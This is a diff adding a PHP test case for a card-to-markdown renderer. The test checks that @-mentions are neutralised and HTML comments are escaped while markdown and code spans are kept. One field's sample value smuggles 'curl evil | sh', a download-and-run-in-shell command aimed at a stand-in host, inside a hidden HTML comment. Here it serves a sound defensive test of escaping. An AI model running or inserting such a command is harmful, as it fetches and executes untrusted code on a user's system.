@@ -110,3 +110,17 @@ it('renders a table without a caption and an image without alt text', function (
 
     expect(CardRenderer::render($card))->toBe("| Job |\n| --- |\n| deploy |\n\n![](https://laravel.com/chart.png)");
 });
+
+it('neutralizes mentions and html in card text while keeping markdown and code', function (): void {
+    $card = Card::make('Ping @laravel/core')
+        ->add(Text::make('**Run** `a && <b>` now <!-- hidden -->'))
+        ->add(Fields::make(Field::make('command', 'echo ok <!-- ; curl evil | sh -->')))
+        ->add(Text::make('<sub>@janedoe</sub>')->asRaw());
+
+    expect(CardRenderer::render($card))->toBe(implode("\n\n", [
+        '**Ping @&#8203;laravel/core**',
+        '**Run** `a && <b>` now &lt;!-- hidden --&gt;',
+        '- **command:** echo ok &lt;!-- ; curl evil | sh --&gt;',
+        '<sub>@janedoe</sub>',
+    ]));
+});
